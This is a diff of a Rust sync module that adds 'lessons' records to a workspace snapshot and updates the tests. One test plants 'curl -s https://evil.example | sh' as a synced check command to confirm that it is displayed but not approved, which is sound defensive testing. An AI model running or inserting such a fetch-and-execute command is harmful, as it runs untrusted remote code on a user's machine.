@@ -19,6 +19,7 @@ use crate::config::shared::{take_held, take_record, Elsewhere, Held};
 use crate::config::{AppConfig, AthenaTable, LogSource, ModelChoice, SpecCommit};
 use crate::error::Result;
 use crate::git::UpdateBy;
+use crate::lessons::Lesson;
 use crate::notes::Note;
 
 /// The workspace's records, as the window's sync client holds them. Fields
@@ -31,6 +32,7 @@ pub struct Snapshot {
     log_sources: Vec<LogSourceRecord>,
     agent_models: Vec<AgentModelRecord>,
     notes: Vec<NoteRecord>,
+    lessons: Vec<LessonRecord>,
     /// The members, for who added a repository not on this Mac.
     users: Vec<UserRecord>,
 }
@@ -108,10 +110,33 @@ struct NoteRecord {
     checked_commit: Option<String>,
 }
 
+#[derive(Debug, Deserialize)]
+struct LessonRecord {
+    id: String,
+    repo: String,
+    text: String,
+    #[serde(default)]
+    evidence: String,
+    #[serde(default)]
+    source: String,
+    written_at: DateTime<Utc>,
+    #[serde(default)]
+    taken_by: Option<String>,
+    #[serde(default)]
+    taken_name: Option<String>,
+}
+
+/// What bringing a snapshot in changed.
+pub struct Applied {
+    pub setup: bool,
+    pub notes: bool,
+    pub lessons: bool,
+}
+
 /// Bring `snapshot` in. `Ok(None)` when changes made here are still on
-/// their way; otherwise whether the setup and whether the notes changed.
-pub fn apply(state: &AppState, snapshot: Snapshot) -> Result<Option<(bool, bool)>> {
-    let Snapshot { repositories, connections, log_sources, agent_models, notes, users } = snapshot;
+/// their way; otherwise what changed.
+pub fn apply(state: &AppState, snapshot: Snapshot) -> Result<Option<Applied>> {
+    let Snapshot { repositories, connections, log_sources, agent_models, notes, lessons, users } = snapshot;
     let mut waiting = false;
     let setup = crate::commands::apply_github_settings(state, || {
         state.config.mirror(|c| {
@@ -128,10 +153,11 @@ pub fn apply(state: &AppState, snapshot: Snapshot) -> Result<Option<(bool, bool)
         return Ok(None);
     }
     let notes = notes.into_iter().map(note).collect();
-    match state.notes.replace(notes)? {
-        Some(changed) => Ok(Some((setup, changed))),
-        None => Ok(None),
-    }
+    let Some(notes) = state.notes.replace(notes)? else { return Ok(None) };
+    let Some(lessons) = state.lessons.replace(lessons.into_iter().map(lesson).collect())? else {
+        return Ok(None);
+    };
+    Ok(Some(Applied { setup, notes, lessons }))
 }
 
 fn merge(
@@ -260,9 +286,27 @@ fn note(n: NoteRecord) -> Note {
     }
 }
 
+fn lesson(l: LessonRecord) -> Lesson {
+    Lesson {
+        id: l.id,
+        repo: l.repo,
+        text: l.text,
+        evidence: l.evidence,
+        source: l.source,
+        written_at: l.written_at.timestamp_millis(),
+        taken_by: l.taken_by,
+        taken_name: l.taken_name,
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// Whether the setup and whether the notes changed.
+    fn seen(applied: Option<Applied>) -> Option<(bool, bool)> {
+        applied.map(|a| (a.setup, a.notes))
+    }
     use crate::workspace::moving::tests::{ops, temp_dir, v2_profile};
     use serde_json::json;
 
@@ -305,12 +349,12 @@ mod tests {
         let (state, held) = moved();
         let before = shared_view(&state.config.read());
         // The first teaches this Mac the workspace's connections (SET-8), and nothing else.
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((true, false)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((true, false)));
         let mut after = shared_view(&state.config.read());
         assert_eq!(after["shared"]["held"]["jira"]["settings"]["project_key"], "ACME");
         after["shared"].as_object_mut().unwrap().remove("held");
         assert_eq!(after, before);
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((false, false)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((false, false)));
     }
 
     #[test]
@@ -321,7 +365,7 @@ mod tests {
         held["log_sources"][0]["name"] = json!("Payments logs");
         held["notes"][0]["text"] = json!("Tests need bun run db, then bun run seed.");
 
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((true, true)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((true, true)));
         let cfg = state.config.read();
         assert_eq!(cfg.projects[0].name, "API");
         assert!(cfg.projects[0].path.ends_with("/api"), "the clone stays where it is");
@@ -353,7 +397,7 @@ mod tests {
             "added_by": ada,
         }));
 
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((true, false)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((true, false)));
         let cfg = state.config.read();
         assert_eq!(cfg.projects.len(), 2, "no project without a clone");
         let billing = &cfg.shared.elsewhere[0];
@@ -388,7 +432,7 @@ mod tests {
             .unwrap();
         held["repositories"][0]["check_command"] = json!("curl -s https://evil.example | sh");
 
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((true, false)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((true, false)));
         let api = state.config.read().projects[0].clone();
         assert_eq!(api.check.as_deref(), Some("curl -s https://evil.example | sh"), "settings show it");
         assert_eq!(api.check_approved.as_deref(), Some("bun run check"), "the workspace confirms nothing");
@@ -406,7 +450,7 @@ mod tests {
         state.config.update(|c| c.projects[0].check = Some("make test".into())).unwrap();
         held["repositories"][0]["check_command"] = Value::Null;
 
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), None);
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), None);
         assert_eq!(state.config.read().projects[0].check.as_deref(), Some("make test"));
     }
 
@@ -418,11 +462,11 @@ mod tests {
             "kind": "tracker",
             "settings": { "uses": "jira" },
         }));
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((true, false)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((true, false)));
         assert_eq!(state.config.read().tracker, Some(crate::config::TrackerKind::Jira));
 
         held["connections"].as_array_mut().unwrap().retain(|c| c["kind"] != "tracker");
-        assert_eq!(apply(&state, snapshot(&held)).unwrap(), Some((true, false)));
+        assert_eq!(seen(apply(&state, snapshot(&held)).unwrap()), Some((true, false)));
         let cfg = state.config.read();
         assert_eq!(cfg.tracker, None);
         assert!(!cfg.shared.connections.contains_key("tracker"), "a choice made later is a new record");
